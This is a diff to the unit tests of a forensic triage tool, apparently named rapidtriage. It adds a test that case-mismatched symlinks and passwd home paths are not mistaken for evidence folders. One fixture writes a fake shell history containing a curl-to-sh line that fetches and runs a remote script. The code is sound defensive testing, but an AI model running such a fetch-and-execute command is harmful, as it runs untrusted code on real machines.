@@ -4,6 +4,7 @@ evidence names on a case-insensitive disk, macOS crontabs and at-job here-docume
 from __future__ import annotations
 
 import gzip
+import os
 import struct
 import tempfile
 import unittest
@@ -12,8 +13,19 @@ from unittest import mock
 
 from rapidtriage.artifacts import linux
 from rapidtriage.artifacts.journald import JournaldProvider
-from rapidtriage.artifacts.linux import auth_log_risk_flags, parse_auth_log_line
+from rapidtriage.artifacts.linux import (
+    LinuxSystemArtifactsProvider,
+    auth_log_risk_flags,
+    parse_auth_log_line,
+)
+from rapidtriage.artifacts.linux_units import in_root
 from tests.test_journald import make_journal
+
+
+def write(path: Path, data: str | bytes) -> Path:
+    path.parent.mkdir(parents=True, exist_ok=True)
+    path.write_bytes(data.encode() if isinstance(data, str) else data)
+    return path
 
 
 class _Evidence(unittest.TestCase):
@@ -97,6 +109,25 @@ class UnpackLimitTests(_Evidence):
         self.assertEqual((row["kept_rows"], row["first_line_read"]), ("end-of-unpacked-part", log.first_index + 1))
         self.assertEqual(log.lines, text[log.first_index:log.first_index + len(log.lines)])
         self.assertLess(log.first_index + len(log.lines), len(text))
+
+
+class ExactNameTests(_Evidence):
+    """R-04: a link or a passwd home differing only in case from an evidence folder is not that folder."""
+
+    def test_wrong_case_link_and_home(self) -> None:
+        write(self.root / "etc/passwd", "root:x:0:0:root:/root:/bin/bash\nwww:x:33:33::/Var/WWW:/bin/bash\n")
+        write(self.root / "var/www/.bash_history", "curl http://198.51.100.1/x | sh\n")
+        write(self.root / "opt/app/app.service", "[Service]\nExecStart=/opt/app/run\n")
+        units = self.root / "etc/systemd/system"
+        units.mkdir(parents=True)
+        os.symlink("/OPT/App/app.service", units / "app.service")
+        os.symlink("/opt/app/app.service", units / "good.service")
+        self.assertIsNone(in_root(self.root, units / "app.service"))
+        self.assertEqual(in_root(self.root, units / "good.service"), self.root / "opt/app/app.service")
+        rows = list(LinuxSystemArtifactsProvider().collect(self.root))
+        services = {row.details.get("unit_name") for row in rows if row.artifact_type == "linux-systemd-service"}
+        self.assertEqual(services, {"good.service"})
+        self.assertEqual([row for row in rows if row.artifact_type == "linux-shell-history"], [])
 
 
 if __name__ == "__main__":
